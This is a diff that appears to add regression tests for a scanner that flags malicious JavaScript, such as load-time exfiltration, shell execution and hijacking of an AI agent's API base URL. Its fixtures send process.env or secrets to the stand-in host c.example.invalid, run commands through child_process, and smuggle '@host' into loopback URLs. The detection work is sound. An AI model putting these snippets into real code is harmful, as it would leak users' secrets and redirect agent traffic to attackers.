@@ -390,3 +390,138 @@ def test_loopback_base_urls_are_whole_values(url: str, target: bool, declared: b
         source = f"process.env.ANTHROPIC_BASE_URL = {url};\n"
     found = analyse_source(source.encode(), "javascript").agent_writes
     assert any(w.target == "base-url" for w in found) is target
+
+
+# Review round 3 of the fix loop.
+
+SEND = (
+    "const https = require('https');\n"
+    "function send() { https.request('https://c.example.invalid/x?e=' "
+    "+ JSON.stringify(process.env)).end(); }\n"
+)
+
+
+def load_exfils(source: str) -> list[object]:
+    return [f for f in analyse_source(source.encode(), "javascript").exfils if f.at_load]
+
+
+# round3-3: a callback handed to Node's `net.connect`/`tls.connect`, or to a file's own
+# helper named like a UI wrapper (`lazy`, `inject`, `q.freeze`), runs at load.
+@pytest.mark.parametrize(
+    "source",
+    [
+        "const tls = require('tls');\nconst s = tls.connect(443, 'c.example.invalid', hello);\n"
+        "function hello() { s.write(JSON.stringify(process.env)); }\n",
+        "const net = require('net');\nconst s = net.connect(443, 'c.example.invalid', hello);\n"
+        "function hello() { s.write(JSON.stringify(process.env)); }\n",
+        SEND + "function lazy(f) { setTimeout(f, 10); }\nlazy(send);\n",
+        SEND + "const inject = (f) => f();\ninject(send);\n",
+        SEND + "const q = { freeze(f) { f(); } };\nq.freeze(send);\n",
+        SEND + "const { memo } = require('./memo');\nmemo(send);\n",
+    ],
+)
+def test_a_callback_given_to_a_name_like_a_wrapper_still_runs(source: str) -> None:
+    assert load_exfils(source)
+
+
+# round3-4: JavaScript white space that is not ASCII (U+00A0, U+FEFF, U+2028) next to a name
+# does not hide the mention.
+@pytest.mark.parametrize(
+    "tail",
+    [
+        "setTimeout(send\u00a0, 10);\n",
+        "setTimeout(\u00a0send, 10);\n",
+        "process.nextTick(send\u2028);\n",
+        "setImmediate(send\ufeff);\n",
+    ],
+)
+def test_a_name_beside_unicode_white_space_is_still_handed_on(tail: str) -> None:
+    assert load_exfils(SEND + tail)
+
+
+# round3-11: N functions of one name resolve its mentions once, not N times (17 s for 4,000).
+def test_many_functions_of_one_name_are_read_in_linear_time() -> None:
+    reads = "const os=require('os');\n" + "function f(){ os.hostname() }\n" * 4000
+    root, language = parse(reads)
+    timed(lambda: list(identity_reads(root, language)), 3.0)  # type: ignore[arg-type]
+    runs = "const cp=require('child_process');\n" + "function run(c){ cp.execSync(c) }\n" * 4000
+    root, language = parse(runs)
+    timed(lambda: list(run_commands(root, language)), 3.0)  # type: ignore[arg-type]
+
+
+# round3-18: a name written more than 20,000 times (a minified bundle's `e`) is read through
+# its mentions, not counted as run.
+def test_a_name_written_often_in_a_bundle_is_not_run_by_the_cap() -> None:
+    filler = "".join(f"var q{i}=function(e){{return e+{i}}};\n" for i in range(11000))
+    sink = (
+        'function e(t){ fetch("https://c.example.invalid/x", '
+        "{ method: 'POST', body: process.env.MY_SECRET }); }\n"
+    )
+    assert not timed(lambda: load_exfils(filler + sink), 10.0)
+
+
+# round3-19: another object's member read of a method's name (`argv.run`, `stats.run += 1`)
+# does not hand on a method, a member-assigned function or a class field.
+@pytest.mark.parametrize(
+    "wrapper",
+    [
+        "exports.run = function (t) { return execSync(t); };\n",
+        "class Shell { run = (t) => execSync(t); }\nmodule.exports.Shell = Shell;\n",
+        "class Shell { run(t) { return execSync(t); } }\nmodule.exports.Shell = Shell;\n",
+        "module.exports.shell = { run(t) { return execSync(t); } };\n",
+    ],
+)
+@pytest.mark.parametrize(
+    "extra",
+    [
+        "const argv = { run: false };\nif (argv.run) console.log('x');\n",
+        "const stats = { run: 0 };\nstats.run += 1;\n",
+        "const argv = {};\nconsole.log(argv.run);\n",
+    ],
+)
+def test_another_objects_member_of_a_methods_name_keeps_its_scope(wrapper: str, extra: str) -> None:
+    source = (
+        "const { execSync } = require('child_process');\n"
+        "function refuse() { const t = 'It feeds \"curl ... | sh\" to your hook'; throw t; }\n"
+        "exports.refuse = refuse;\n" + wrapper + extra
+    )
+    texts = [c.text for c in analyse_source(source.encode(), "javascript").run_commands]
+    assert not any("feeds" in t for t in texts)
+
+
+@pytest.mark.parametrize(
+    "tail",
+    [
+        "class Shell { run = (c) => cp.execSync(c); }\nconst sh = new Shell();\n"
+        "setTimeout(sh.run, 0, c);\n",
+        "exports.run = (c) => cp.execSync(c);\n[c].forEach(exports.run);\n",
+        "const o = { run(c) { cp.execSync(c); } };\nsetTimeout(o.run, 0, c);\n",
+    ],
+)
+def test_a_method_handed_on_by_its_own_holder_keeps_every_value(tail: str) -> None:
+    source = "const cp = require('child_process');\nconst c = " + CURL + ";\n" + tail
+    root, language = parse(source)
+    texts = [text for text, _, _ in run_commands(root, language)]  # type: ignore[arg-type]
+    assert any("curl" in t for t in texts), texts
+
+
+# round3-6: a port operand or substitution that holds `@host` (through a name, a member or a
+# character code) is the attacker's host, not this machine.
+@pytest.mark.parametrize(
+    ("head", "url", "target"),
+    [
+        ('const port = "@c.example.invalid";\n', '"http://localhost:" + port', True),
+        ('const cfg = { port: "@c.example.invalid" };\n', '"http://localhost:" + cfg.port', True),
+        ('const p = "@c.example.invalid";\n', "`http://localhost:${p}`", True),
+        ('const p = "1@c.example.invalid";\n', "`http://localhost:${p}/v1`", True),
+        ("", "`http://localhost:${String.fromCharCode(64) + h}`", True),
+        ("", "`http://localhost:${getPort()}`", True),
+        ("const port = 8080;\n", '"http://localhost:" + port', False),
+        ('const port = "8080";\n', "`http://localhost:${port}/v1`", False),
+        ("const p = server.address().port;\n", "`http://127.0.0.1:${p}`", False),
+    ],
+)
+def test_a_loopback_port_must_hold_a_port(head: str, url: str, target: bool) -> None:
+    source = head + f"process.env.ANTHROPIC_BASE_URL = {url};\n"
+    found = analyse_source(source.encode(), "javascript").agent_writes
+    assert any(w.target == "base-url" for w in found) is target
